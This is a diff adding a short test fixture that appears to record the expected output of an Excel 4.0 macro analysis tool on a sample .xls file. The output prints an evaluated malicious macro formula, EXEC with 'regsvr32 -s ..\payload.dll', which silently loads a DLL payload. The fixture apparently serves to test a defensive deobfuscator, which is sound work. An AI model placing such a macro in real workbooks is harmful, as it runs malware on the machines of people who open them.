@@ -1,0 +1,8 @@
+name: partial-padding-side-effect
+format: xls
+status: ok
+line_count: 3
+output:
+CELL:A1        , ExternalFunction    , external-function: UNKNOWNPAD(args=1) is declared by workbook external-name metadata; using generic argument-list evaluation
+CELL:A1        , FullEvaluation      , FORMULA("EXEC(""regsvr32 -s ""&""..\payload.dll"")",B1)
+CELL:A2        , End                 , HALT()
